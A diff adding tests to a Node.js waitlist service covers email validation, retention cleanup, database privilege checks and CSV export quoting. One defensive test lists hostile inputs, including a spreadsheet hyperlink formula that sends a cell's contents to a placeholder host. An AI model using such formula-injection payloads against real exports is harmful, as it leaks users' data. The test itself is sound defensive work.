@@ -30,6 +30,13 @@ test('AC1、AC2：登記一筆；大小寫、全形、重複登記都只有一�
   assert.deepEqual(await list('opensaid'), []);
 });
 
+test('網頁收得下的 Email，資料庫也收得下（兩邊同一條規則）', async () => {
+  await wipe();
+  const good = ["o'neil+job@example.co.uk", 'x_1@a-b.io', 'a&b=c~d@example.com', '_a.b-c@sub.example.com', '9@xn--fiqs8s.example.com', 'a@b.xn--p1ai'];
+  for (const email of good) assert.deepEqual(await s.send('openwhy', 'notify', { email }), { status: 200, ok: true }, email);
+  assert.equal((await list('openwhy')).length, good.length);
+});
+
 test('同時送出同一個 Email 也只有一筆', async () => {
   await wipe();
   const all = await Promise.all(Array.from({ length: 12 }, () => s.send('opensaid', 'notify', { email: 'same@example.com' })));
@@ -127,6 +134,47 @@ test('AC8：一站的密鑰進不了另一站；網站的帳號讀不到名單',
   await web.end();
 });
 
+test('AC6：寄完通知後標記名單，之後才登記的不算；標過的 30 天後會刪', async () => {
+  await wipe();
+  await s.send('openwhy', 'notify', { email: 'told@example.com' });
+  const run = (...a) => promisify(execFile)('node', [fileURLToPath(new URL('../admin.mjs', import.meta.url)), 'openwhy', ...a], { env: { ...process.env, NOTIFY_ADMIN_URL: s.sites.openwhy.admin } }).then((r) => r.stdout, (e) => e.stderr);
+  const file = path.join(s.tmp, 'sent.csv');
+  await run('export', file);
+  await s.send('openwhy', 'notify', { email: 'late@example.com' });
+  assert.match(await run('notified', file), /檔案裡 1 人，這次標記 1 人/);
+  await s.own.openwhy`update waitlist set notified_at = notified_at - interval '31 days'`;
+  await fetch(`${s.sites.openwhy.url}/cdn-cgi/handler/scheduled`);
+  assert.deepEqual(await list('openwhy'), ['late@example.com']);
+});
+
+test('網站密鑰外洩時，也塞不進會變成試算表公式的內容', async () => {
+  await wipe();
+  const web = postgres(s.sites.openwhy.web, { max: 1 });
+  for (const bad of ['=hyperlink("http://x.invalid/?"&a3,"x")@x', '+1@example.com', 'a,b@example.com', 'a@example.com\n=1+1']) await assert.rejects(web`select notify_add(${bad}, 'price', '2026-12-27')`, (e) => e.code === '23514', bad);
+  await web.end();
+});
+
+test('帳號權限給太大時（例如用 Neon 主控台建立），建表會整份取消', async () => {
+  const root = s.sites.openwhy.admin, top = postgres(root, { max: 1 });
+  await top.unsafe('create database wide'); await top.unsafe("create role wide_web login password 'x'"); await top.unsafe('grant pg_read_all_data to wide_web');
+  await top.end();
+  const u = new URL(root); u.pathname = '/wide';
+  const own = postgres(u.href, { max: 1, onnotice: () => {} });
+  const schema = (await readFile(new URL('../schema.sql', import.meta.url), 'utf8')).replaceAll('notify_web', 'wide_web');
+  await assert.rejects(own.unsafe(schema), /已全部取消/);
+  await own.unsafe('rollback');
+  assert.equal((await own`select to_regclass('public.waitlist') as t`)[0].t, null);
+  await own.end();
+});
+
+test('設定：不留請求紀錄（裡面有 IP）；部署前會重建並檢查', async () => {
+  for (const x of ['openwhy', 'opensaid']) {
+    const c = await readFile(new URL(`../wrangler.${x}.jsonc`, import.meta.url), 'utf8');
+    assert.match(c, /"invocation_logs": false/);
+    assert.ok(c.includes(`run build && node ready.mjs ${x}`));
+  }
+});
+
 test('AC14：看人數與匯出；連錯站會擋、檔案不覆蓋、只有自己能讀', async () => {
   await wipe();
   await s.send('openwhy', 'notify', { email: 'a@example.com' });
@@ -136,7 +184,7 @@ test('AC14：看人數與匯出；連錯站會擋、檔案不覆蓋、只有自�
   assert.match(await run(['opensaid', 'count']), /不是 opensaid 的/);
   const file = path.join(s.tmp, 'list.csv');
   assert.match(await run(['openwhy', 'export', file]), /匯出 2 筆/);
-  assert.match(await readFile(file, 'utf8'), /a@example\.com,practice,\d{4}-/);
+  assert.match(await readFile(file, 'utf8'), /"a@example\.com","practice","\d{4}-/);
   assert.equal((await stat(file)).mode & 0o777, 0o600);
   assert.match(await run(['openwhy', 'export', file]), /沒有覆蓋/);
 });
